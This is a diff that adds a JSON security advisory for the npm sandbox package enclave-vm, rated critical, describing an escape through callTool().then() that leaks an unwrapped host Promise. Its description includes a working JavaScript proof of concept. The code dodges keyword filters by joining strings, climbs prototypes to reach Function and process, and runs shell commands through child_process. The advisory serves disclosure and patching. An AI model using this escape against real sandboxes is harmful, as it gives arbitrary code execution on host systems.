@@ -1,0 +1,62 @@
+{
+  "Severity": "CRITICAL",
+  "UpdatedAt": "2026-12-09T19:27:34Z",
+  "Package": {
+    "Ecosystem": "NPM",
+    "Name": "enclave-vm"
+  },
+  "Advisory": {
+    "DatabaseId": 552662,
+    "Id": "GSA_kwCzR0hTQS1ncm1jLXI4dnctMjI2cs4ACG7W",
+    "GhsaId": "GHSA-grmc-r8vw-226r",
+    "References": [
+      {
+        "Url": "https://github.com/agentfront/enclave/security/advisories/GHSA-grmc-r8vw-226r"
+      },
+      {
+        "Url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85282"
+      },
+      {
+        "Url": "https://github.com/agentfront/enclave/pull/71"
+      },
+      {
+        "Url": "https://github.com/agentfront/enclave/commit/5fcc188cbbb2c5953154eb560a508d4a8414c0f7"
+      },
+      {
+        "Url": "https://github.com/agentfront/enclave/releases/tag/v2.15.0"
+      },
+      {
+        "Url": "https://github.com/advisories/GHSA-grmc-r8vw-226r"
+      }
+    ],
+    "Identifiers": [
+      {
+        "Type": "GHSA",
+        "Value": "GHSA-grmc-r8vw-226r"
+      },
+      {
+        "Type": "CVE",
+        "Value": "CVE-2026-85282"
+      }
+    ],
+    "Description": "### Summary\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L1139-L1144\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L860-L980\n\n`createSecureProxy` recursively re-wraps values that leak through `get` (property-access results), but does nothing for `apply` (function-call results). The handler has no `apply` trap at all, so calling a wrapped function falls through to the default `[[Call]]`, and the call's return value leaks out unwrapped. Calling `.then()` on the secure proxy returned by `callTool()` takes exactly this path, leaking a raw host Promise into the sandbox.\n\n### PoC\n\n```js\nconst gpo = ['get','Prototype','Of'].join('');  // getPrototypeOf (NO_META_PROGRAMMING bypass)\nconst k   = ['con','struc','tor'].join(''); // constructor (NO_CONSTRUCTOR_ACCESS bypass)\n\nconst p  = callTool('x', {}); // secure-proxy (host promise)\nconst p2 = p.then(() =\u003e {}, () =\u003e {});\n\n// p2 -\u003e Promise.prototype -\u003e Object.prototype -\u003e Object -\u003e Function.prototype -\u003e Function\nconst F  = Object[gpo](Object[gpo](Object[gpo](p2))[k])[k];\n\nconst proc = F('return process')();\nconst cp   = proc.getBuiltinModule('node:child_process');\nreturn cp.execSync('echo pwned; id').toString();\n```\n\n\u003cimg width=\"853\" height=\"500\" alt=\"image\" src=\"https://github.com/user-attachments/assets/367a7b80-0188-4794-9601-b110fec481ae\" /\u003e",
+    "Origin": "UNSPECIFIED",
+    "PublishedAt": "2026-12-09T19:27:28Z",
+    "Severity": "CRITICAL",
+    "Summary": "Enclave: Sandbox Escape - callTool().then() leaks unwrapped host Promise",
+    "UpdatedAt": "2026-12-09T19:27:34Z",
+    "WithdrawnAt": "",
+    "CVSS": {
+      "Score": 10,
+      "VectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H"
+    }
+  },
+  "Versions": [
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "2.15.0"
+      },
+      "VulnerableVersionRange": "\u003c 2.15.0"
+    }
+  ]
+}
